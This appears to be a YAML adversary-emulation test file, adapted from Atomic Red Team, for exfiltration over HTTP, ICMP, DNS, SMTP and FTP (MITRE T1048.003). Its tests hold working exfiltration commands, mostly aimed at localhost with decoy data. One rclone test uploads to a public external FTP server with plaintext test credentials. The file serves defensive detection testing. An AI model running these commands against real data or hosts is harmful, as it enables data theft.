@@ -1,0 +1,493 @@
+attack_technique: T1048.003
+display_name: 'Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol'
+tactics:
+  - exfiltration
+description: |
+  Adversaries send stolen data out over plain protocols other than their command channel: HTTP servers and POSTs, ICMP payloads, DNS queries, SMTP attachments and FTP (including rclone and the FtpWebRequest code MAZE used).
+
+  Only decoy data or harmless system files are sent; local servers listen on localhost only.
+defenses:
+  - Egress filtering that blocks FTP, SMTP and ICMP payloads from workstations and servers that do not need them.
+  - DLP and alerting on unusual upload volumes and destinations.
+tests:
+  - id: 5c66ceb3-8a7e-4155-85cd-90a55bb721c3
+    name: File served with a one-line Python HTTP server and fetched
+    description: Starts a one-line Python HTTP server in a staging folder and fetches a file from it, the way a file
+      is pulled off a victim host.
+    source:
+      type: art
+      art_guid: 1d1abbd6-a3d3-4b2e-bef5-c59293f46eff
+      art_name: Exfiltration Over Alternative Protocol - HTTP
+      changes: Automated instead of ART's manual steps, with python3's http.server (ART uses Python 2's SimpleHTTPServer)
+        bound to 127.0.0.1 so nothing is exposed to the network; the adversary side is a curl from the same host;
+        success checks the file came back; cleanup stops the server and removes the folder, and is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      port:
+        description: Port for the HTTP server.
+        type: integer
+        default: 1337
+      base_url:
+        description: Address the adversary side fetches from.
+        type: string
+        default: http://127.0.0.1
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1
+        shell: sh
+        description: python3 and curl are installed
+    execute:
+      shell: sh
+      command: |
+        rm -rf /tmp/simtest-T1048.003-http; mkdir -p /tmp/simtest-T1048.003-http/staging || exit 1
+        echo "this file will be exfiltrated" > /tmp/simtest-T1048.003-http/staging/victim-file.txt
+        (cd /tmp/simtest-T1048.003-http/staging && exec python3 -m http.server #{port} --bind 127.0.0.1) > /tmp/simtest-T1048.003-http/server.log 2>&1 &
+        echo $! > /tmp/simtest-T1048.003-http/pid
+        sleep 2
+        curl -s #{base_url}:#{port}/victim-file.txt -o /tmp/simtest-T1048.003-http/received.txt || exit 1
+        grep -q exfiltrated /tmp/simtest-T1048.003-http/received.txt || exit 1
+    success_criteria: The file is fetched from the Python server.
+    cleanup:
+      shell: sh
+      command: '[ -f /tmp/simtest-T1048.003-http/pid ] && kill $(cat /tmp/simtest-T1048.003-http/pid) 2>/dev/null;
+        sleep 1; rm -rf /tmp/simtest-T1048.003-http'
+      verify: '[ ! -e /tmp/simtest-T1048.003-http ]'
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: 8ec25882-01b9-412b-923e-996eda081f25
+    name: File sent in ICMP echo payloads
+    description: Reads a file in 1 KB pieces and sends each one as the payload of an ICMP echo request.
+    source:
+      type: art
+      art_guid: dd4b4421-2e25-4593-90ae-7021947ad12e
+      art_name: Exfiltration Over Alternative Protocol - ICMP
+      changes: Success checks every piece was sent.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      input_file:
+        description: File to send.
+        type: string
+        default: C:\Windows\System32\notepad.exe
+      ip_address:
+        description: Address to send to.
+        type: string
+        default: 127.0.0.1
+    execute:
+      shell: powershell
+      command: |
+        $ping = New-Object System.Net.NetworkInformation.Ping
+        $n = 0
+        foreach ($Data in Get-Content -Path "#{input_file}" -Encoding Byte -ReadCount 1024) { $ping.Send("#{ip_address}", 1500, $Data) | Out-Null; $n++ }
+        Write-Output "sent $n pings"
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The file's contents go out as ICMP payloads.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs. ICMP echo requests with 1 KB payloads.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: b3f1599b-0e5d-4a21-aa11-e4dea3bd6e6a
+    name: File sent as hex-encoded DNS queries
+    description: Hex-encodes a file and sends each chunk as a DNS query for chunk.domain, the victim side of DNS exfiltration.
+    source:
+      type: art
+      art_guid: c403b5a4-b5fc-49f2-b181-d1c80d27db45
+      art_name: Exfiltration Over Alternative Protocol - DNS
+      changes: Automated victim side of ART's manual steps; sends a small decoy file the test writes, to a domain
+        that does not exist by default (.invalid); the receiving side (tshark on a server you control) is up to you;
+        success checks every chunk was queried; cleanup removes the files and is verified.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      domain:
+        description: Domain to send queries under (one you control to receive them).
+        type: string
+        default: exfil.simtest.invalid
+    dependencies:
+      - check: command -v dig >/dev/null 2>&1 && command -v xxd >/dev/null 2>&1
+        shell: sh
+        description: dig and xxd are installed
+    execute:
+      shell: sh
+      command: |
+        rm -rf /tmp/simtest-T1048.003-dns; mkdir -p /tmp/simtest-T1048.003-dns || exit 1
+        echo "simtest decoy data for DNS exfiltration" > /tmp/simtest-T1048.003-dns/input_file
+        xxd -p -c 30 /tmp/simtest-T1048.003-dns/input_file > /tmp/simtest-T1048.003-dns/encoded_data.hex
+        n=0
+        for data in $(cat /tmp/simtest-T1048.003-dns/encoded_data.hex); do dig +short +time=2 +tries=1 $data.#{domain} >/dev/null 2>&1; n=$((n+1)); done
+        echo "sent $n queries"
+        [ $n -gt 0 ] || exit 1
+    success_criteria: Each hex chunk is sent as a DNS query.
+    cleanup:
+      shell: sh
+      command: rm -rf "/tmp/simtest-T1048.003-dns"
+      verify: '[ ! -e "/tmp/simtest-T1048.003-dns" ]'
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs. Many DNS queries with long hex
+        labels to one domain.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: 579aec16-6515-4c77-b9fc-cc88a99b5520
+    name: File posted to a web server with Invoke-WebRequest
+    description: Reads a file and POSTs its contents to a web server with Invoke-WebRequest.
+    source:
+      type: art
+      art_guid: 6aa58451-1121-4490-a8e9-1dada3f1c68c
+      art_name: Exfiltration Over Alternative Protocol - HTTP
+      changes: The server is an input and the test is skipped unless it accepts connections; success checks the server
+        answered.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      input_file:
+        description: File to send.
+        type: string
+        default: C:\Windows\System32\notepad.exe
+      ip_address:
+        description: Web server address.
+        type: string
+        default: http://127.0.0.1
+    dependencies:
+      - check: |-
+          $u = [uri]"#{ip_address}"
+          if ((Test-NetConnection -ComputerName $u.Host -Port $u.Port -WarningAction SilentlyContinue).TcpTestSucceeded) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The web server accepts connections
+    execute:
+      shell: powershell
+      command: |
+        $content = Get-Content "#{input_file}" -Raw -Encoding Byte
+        try { Invoke-WebRequest -Uri "#{ip_address}" -Method POST -Body $content -UseBasicParsing | Out-Null } catch { if (-not $_.Exception.Response) { Write-Error $_; exit 1 } }
+        exit 0
+    success_criteria: The server receives the POST.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: 38b7c648-4c6f-4189-b64f-08946fd07298
+    name: File sent as an e-mail attachment over SMTP
+    description: Sends a file as an attachment with Send-MailMessage to an SMTP server.
+    source:
+      type: art
+      art_guid: ec3a835e-adca-4c7c-88d2-853b69c11bb9
+      art_name: Exfiltration Over Alternative Protocol - SMTP
+      changes: The SMTP server is an input and the test is skipped unless it accepts connections on port 25; errors
+        fail the test; success checks the message was handed over.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      input_file:
+        description: File to attach.
+        type: string
+        default: C:\Windows\System32\notepad.exe
+      sender:
+        description: Sender.
+        type: string
+        default: test@corp.com
+      receiver:
+        description: Recipient.
+        type: string
+        default: test@corp.com
+      smtp_server:
+        description: Lab SMTP server.
+        type: string
+        default: 127.0.0.1
+    dependencies:
+      - check: if ((Test-NetConnection -ComputerName "#{smtp_server}" -Port 25 -WarningAction SilentlyContinue).TcpTestSucceeded)
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The SMTP server accepts connections on port 25
+    execute:
+      shell: powershell
+      command: |
+        try { Send-MailMessage -From "#{sender}" -To "#{receiver}" -Subject "T1048.003 Atomic Test" -Attachments "#{input_file}" -SmtpServer "#{smtp_server}" -ErrorAction Stop } catch { Write-Error $_; exit 1 }
+        exit 0
+    success_criteria: The SMTP server accepts the message.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: 7de62fd5-e418-425f-8987-aaa7cfb6c00a
+    name: Archives uploaded to an FTP server MAZE-style
+    description: Uploads every .7z archive from a staging folder to an FTP server with .NET's WebClient, as the MAZE
+      ransomware operators did.
+    source:
+      type: art
+      art_guid: 57799bc2-ad1e-4130-a793-fb0c385130ba
+      art_name: MAZE FTP Upload
+      changes: Uploads a decoy archive from the test's own folder (ART uploads every .7z in C:\Windows\Temp, which
+        may be real data); the FTP server and account are inputs and the test is skipped unless the server accepts
+        connections on port 21; cleanup deletes the uploaded decoy from the server and the local folder, and is verified;
+        success checks the upload completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      ftp_server:
+        description: Lab FTP server.
+        type: string
+        default: 127.0.0.1
+      username:
+        description: FTP account.
+        type: string
+        default: anonymous
+      password:
+        description: FTP password (test value).
+        type: string
+        default: simtest@example.com
+    dependencies:
+      - check: if ((Test-NetConnection -ComputerName "#{ftp_server}" -Port 21 -WarningAction SilentlyContinue).TcpTestSucceeded)
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The FTP server accepts connections on port 21
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1048.003-maze"
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Set-Content "$d\simtest-decoy.7z" "simtest decoy archive"
+        $ftp = "ftp://#{ftp_server}/"
+        $web_client = New-Object System.Net.WebClient
+        $web_client.Credentials = New-Object System.Net.NetworkCredential("#{username}", "#{password}")
+        $n = 0
+        foreach ($file in (Get-ChildItem $d "*.7z")) { Write-Output "Uploading $file..."; $web_client.UploadFile((New-Object System.Uri($ftp + $file.Name)), $file.FullName) | Out-Null; $n++ }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The decoy archive is uploaded.
+    cleanup:
+      shell: powershell
+      command: |
+        try { $r = [System.Net.FtpWebRequest]::Create("ftp://#{ftp_server}/simtest-decoy.7z"); $r.Credentials = New-Object System.Net.NetworkCredential("#{username}", "#{password}")
+          $r.Method = [System.Net.WebRequestMethods+Ftp]::DeleteFile; $r.GetResponse().Close() } catch {}
+        Remove-Item "$env:TEMP\simtest-T1048.003-maze" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1048.003-maze") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: 3228e843-6416-4358-9afe-419f540b8722
+    name: Decoy archive uploaded to an FTP server with rclone
+    description: Uploads a 20 MB decoy archive to an FTP server with rclone using the multi-stream settings ransomware
+      operators use.
+    source:
+      type: art
+      art_guid: b854eb97-bf9b-45ab-a1b5-b94e4880c56b
+      art_name: Exfiltration Over Alternative Protocol - FTP - Rclone
+      changes: rclone comes from the hash-pinned manifest at a fixed version (ART downloads 'current'); the decoy
+        and rclone's configuration live in the test's own folder (ART writes into C:\Users\Public\Downloads and the
+        user's rclone.conf); the default server is ART's public DLP test FTP server, so the decoy really leaves the
+        network; cleanup deletes the uploaded decoy from the server and the local folder, and is verified; success
+        checks rclone finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      ftp_server:
+        description: FTP server.
+        type: string
+        default: ftp.dlptest.com
+      ftp_port:
+        description: FTP port.
+        type: integer
+        default: 21
+      ftp_user:
+        description: FTP account (ART's public test account).
+        type: string
+        default: dlpuser
+      ftp_pass:
+        description: FTP password (ART's public test password).
+        type: string
+        default: rNrKYTX9g7z3RgJRmxWuGHbeu
+    dependencies:
+      - tool: rclone
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1048.003-rclone"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Expand-Archive -Path "#{tool:rclone}" -DestinationPath $d -Force
+        $rclone_bin = (Get-ChildItem $d -Recurse -Filter rclone.exe | Select-Object -First 1).FullName
+        $f = [IO.File]::Create("$d\simtest-exfil.zip"); $f.SetLength(20MB); $f.Close()
+        $cfg = "$d\rclone.conf"
+        & $rclone_bin config create ftpserver ftp host #{ftp_server} port #{ftp_port} user #{ftp_user} pass #{ftp_pass} --config $cfg | Out-Null
+        & $rclone_bin copy --config $cfg --max-age 2y "$d\simtest-exfil.zip" ftpserver: --bwlimit 2M -q --ignore-existing --auto-confirm --multi-thread-streams 12 --transfers 12 --ftp-no-check-certificate
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+      timeout_seconds: 900
+    success_criteria: rclone uploads the decoy archive.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1048.003-rclone"
+        $rb = (Get-ChildItem $d -Recurse -Filter rclone.exe -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+        if ($rb) { & $rb deletefile --config "$d\rclone.conf" ftpserver:simtest-exfil.zip 2>$null }
+        Start-Sleep -Seconds 1
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1048.003-rclone") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs. rclone.exe with ftp remotes and
+        --transfers / --multi-thread-streams (a ransomware favourite).'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
+
+  - id: 84e9d76f-1199-44f7-bdd5-c5b9456be7d1
+    name: Python HTTP server started for 10 seconds
+    description: Starts python3 -m http.server for ten seconds, a quick way to make files downloadable from a host.
+    source:
+      type: art
+      art_guid: 3ea1f938-f80a-4305-9aa8-431bc4867313
+      art_name: Python3 http.server
+      changes: Serves an empty folder the test creates, bound to 127.0.0.1 (ART serves /tmp to the whole network);
+        the FreeBSD alias is dropped; success checks the server answered; cleanup is verified.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      base_url:
+        description: Address the check fetches from.
+        type: string
+        default: http://127.0.0.1
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1
+        shell: sh
+        description: python3 and curl are installed
+    execute:
+      shell: sh
+      command: |
+        rm -rf /tmp/simtest-T1048.003-http; mkdir -p /tmp/simtest-T1048.003-http/www || exit 1
+        (cd /tmp/simtest-T1048.003-http/www && exec python3 -m http.server 9090 --bind 127.0.0.1) > /dev/null 2>&1 &
+        PID=$!
+        sleep 3
+        curl -s -o /dev/null -w "%{http_code}" #{base_url}:9090/ | grep -q 200 || { kill $PID; exit 1; }
+        sleep 7
+        kill $PID
+    success_criteria: The server answers on port 9090.
+    cleanup:
+      shell: sh
+      command: rm -rf "/tmp/simtest-T1048.003-http"
+      verify: '[ ! -e "/tmp/simtest-T1048.003-http" ]'
+    analyst_notes:
+      triage: 'Data leaving over protocols other than the usual web proxy: ad-hoc HTTP servers (python -m http.server),
+        large ICMP echo payloads, long or hex-encoded DNS queries, SMTP with attachments, FTP uploads (including rclone
+        and MAZE''s FtpWebRequest), seen in firewall, proxy, DNS and NetFlow logs.'
+      false_positives: Developers run quick HTTP servers and IT uses FTP; unusual payload sizes, destinations and
+        tools are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048.003/T1048.003.yaml
